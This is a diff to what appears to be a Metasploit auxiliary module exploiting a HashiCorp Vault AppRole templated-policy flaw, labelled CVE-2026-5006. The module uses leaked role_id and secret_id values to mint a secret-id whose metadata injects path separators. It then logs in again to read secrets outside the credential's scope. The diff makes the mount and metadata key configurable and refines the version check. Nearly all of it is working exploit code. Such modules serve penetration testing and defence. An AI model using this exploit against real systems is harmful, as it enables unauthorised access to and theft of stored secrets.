@@ -42,13 +42,17 @@ class MetasploitModule < Msf::Auxiliary
           'Stability' => [CRASH_SAFE],
           'Reliability' => [],
           'SideEffects' => [IOC_IN_LOGS]
+        },
+        'DefaultOptions' => {
+          'RPORT' => 8200
         }
       )
     )
 
     register_options(
       [
-        Opt::RPORT(8200),
+        OptString.new('APPROLE_MOUNT', [true, 'AppRole auth mount name', 'approle']),
+        OptString.new('METADATA_KEY', [true, 'Secret-id metadata key used by the templated policy', 'scope']),
         OptString.new('TARGETURI', [true, 'Base path to the Vault API', '/']),
         OptString.new('ROLE_ID', [true, 'AppRole role_id of the leaked credential']),
         OptString.new('SECRET_ID', [true, 'AppRole secret_id of the leaked credential']),
@@ -80,7 +84,7 @@ class MetasploitModule < Msf::Auxiliary
   end
 
   def approle_login(role_id, secret_id)
-    res = vault_request(nil, 'POST', 'auth/approle/login', { 'role_id' => role_id, 'secret_id' => secret_id })
+    res = vault_request(nil, 'POST', "auth/#{datastore['APPROLE_MOUNT']}/login", { 'role_id' => role_id, 'secret_id' => secret_id })
     return nil unless res&.code == 200
 
     res.get_json_document.dig('auth', 'client_token')
@@ -93,10 +97,13 @@ class MetasploitModule < Msf::Auxiliary
     version = res.get_json_document['version']
     return Exploit::CheckCode::Detected('Vault responded but did not report a version') if version.nil? || version.empty?
 
-    if Rex::Version.new(version) < Rex::Version.new('2.0.4')
+    parsed_version = Rex::Version.new(version.split('+', 2).first)
+    if parsed_version < Rex::Version.new('0.11.0')
+      Exploit::CheckCode::Safe("HashiCorp Vault #{version} predates the affected versions")
+    elsif parsed_version < Rex::Version.new('2.0.4')
       Exploit::CheckCode::Appears("HashiCorp Vault #{version} is affected by CVE-2026-5006")
     else
-      Exploit::CheckCode::Safe("HashiCorp Vault #{version} is patched (>= 2.0.4)")
+      Exploit::CheckCode::Detected("HashiCorp Vault #{version} supports the deny_slash_in_templated_paths mitigation, but its configuration could not be determined")
     end
   end
 
@@ -106,18 +113,10 @@ class MetasploitModule < Msf::Auxiliary
     fail_with(Failure::NoAccess, 'AppRole login failed with the supplied ROLE_ID / SECRET_ID') unless t1
     print_good("Authenticated with the leaked AppRole credential (token #{t1[0, 12]}...)")
 
-    # 2) baseline: the target secret should be out of scope for this credential
-    base = vault_request(t1, 'GET', datastore['SECRET_PATH'])
-    if base&.code == 200
-      print_warning("#{datastore['SECRET_PATH']} is already readable with the base credential; no escalation required")
-    else
-      print_status("Baseline read of #{datastore['SECRET_PATH']} denied (HTTP #{base ? base.code : 'n/a'}), attempting slash injection")
-    end
-
-    # 3) self-rotate: mint a secret-id whose metadata.scope traverses path separators
+    # 2) self-rotate: mint a secret-id whose metadata.scope traverses path separators
     res = vault_request(
-      t1, 'POST', "auth/approle/role/#{datastore['APPROLE_NAME']}/secret-id",
-      { 'metadata' => { 'scope' => datastore['INJECT_SCOPE'] }.to_json }
+      t1, 'POST', "auth/#{datastore['APPROLE_MOUNT']}/role/#{datastore['APPROLE_NAME']}/secret-id",
+      { 'metadata' => { datastore['METADATA_KEY'] => datastore['INJECT_SCOPE'] }.to_json }
     )
     unless res&.code == 200
       fail_with(Failure::NoAccess, "secret-id self-rotation denied (HTTP #{res ? res.code : 'n/a'}); the credential lacks create/update on auth/approle/role/#{datastore['APPROLE_NAME']}/secret-id")
@@ -125,6 +124,14 @@ class MetasploitModule < Msf::Auxiliary
     evil = res.get_json_document.dig('data', 'secret_id')
     fail_with(Failure::UnexpectedReply, 'Rotation succeeded but no secret_id was returned') if evil.nil?
     print_good("Minted secret-id with injected metadata.scope=#{datastore['INJECT_SCOPE']} (#{evil[0, 12]}...)")
+
+    # 3) baseline: the target secret should be out of scope for this credential
+    base = vault_request(t1, 'GET', datastore['SECRET_PATH'])
+    if base&.code == 200
+      print_warning("#{datastore['SECRET_PATH']} is already readable with the base credential; no escalation required")
+    else
+      print_status("Baseline read of #{datastore['SECRET_PATH']} denied (HTTP #{base ? base.code : 'n/a'}), attempting slash injection")
+    end
 
     # 4) authenticate with the injected secret-id: the templated path now traverses
     t2 = approle_login(datastore['ROLE_ID'], evil)
